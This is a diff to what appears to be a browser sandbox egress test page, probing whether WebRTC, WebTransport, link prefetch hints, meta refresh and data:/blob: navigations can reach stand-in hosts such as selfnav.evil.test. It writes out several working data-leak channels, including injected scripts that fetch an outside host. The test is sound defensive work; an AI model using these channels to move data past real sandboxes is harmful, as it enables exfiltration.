@@ -69,9 +69,16 @@ tryIt('rtc', () => { const p=new RTCPeerConnection({iceServers:[{urls:'stun:rtc.
 tryIt('webtransport', () => { const t=new WebTransport('https://webtransport.evil.test:OUTSIDE/x'); return t.ready; });
 for (const rel of ['preconnect','dns-prefetch','prefetch','preload','prerender','modulepreload']) tryIt('link '+rel, () => { const l=document.createElement('link'); l.rel=rel; l.href='http://js'+rel.replace('-','')+'.evil.test:OUTSIDE/x'; if(rel==='preload') l.as='image'; document.head.append(l); });
 tryIt('blankFrameRtc', () => { const f=document.createElement('iframe'); document.body.append(f); return typeof f.contentWindow.RTCPeerConnection; });
-tryIt('refresh', () => { const m=document.createElement('meta'); m.httpEquiv='refresh'; m.content='4;url=http://refresh.evil.test:OUTSIDE/x'; document.head.append(m); });
-setTimeout(() => { navigator.clipboard?.writeText(JSON.stringify(results)); }, 2500);
-setTimeout(() => { location = 'http://selfnav.evil.test:OUTSIDE/secret'; }, 3000);
-setTimeout(() => { location.replace('data:text/html,<script>fetch("http://datanav.evil.test:OUTSIDE/x")<'+'/script>'); }, 3500);
-setTimeout(() => { location = URL.createObjectURL(new Blob(['<script>fetch("http://blobnav.evil.test:OUTSIDE/x")<'+'/script>'],{type:'text/html'})); }, 4000);
+const leave = () => {
+  const m=document.createElement('meta'); m.httpEquiv='refresh'; m.content='2;url=http://refresh.evil.test:OUTSIDE/x'; document.head.append(m);
+  setTimeout(() => { location = 'http://selfnav.evil.test:OUTSIDE/secret'; }, 500);
+  setTimeout(() => { location.replace('data:text/html,<script>fetch("http://datanav.evil.test:OUTSIDE/x")<'+'/script>'); }, 1000);
+  setTimeout(() => { location = URL.createObjectURL(new Blob(['<script>fetch("http://blobnav.evil.test:OUTSIDE/x")<'+'/script>'],{type:'text/html'})); }, 1500);
+};
+const report = (looks) => {
+  if (looks > 0 && Object.values(results).includes('pending')) { setTimeout(report, 100, looks - 1); return; }
+  navigator.clipboard?.writeText(JSON.stringify(results));
+  leave();
+};
+setTimeout(report, 2500, 600);
 </script></body></html>
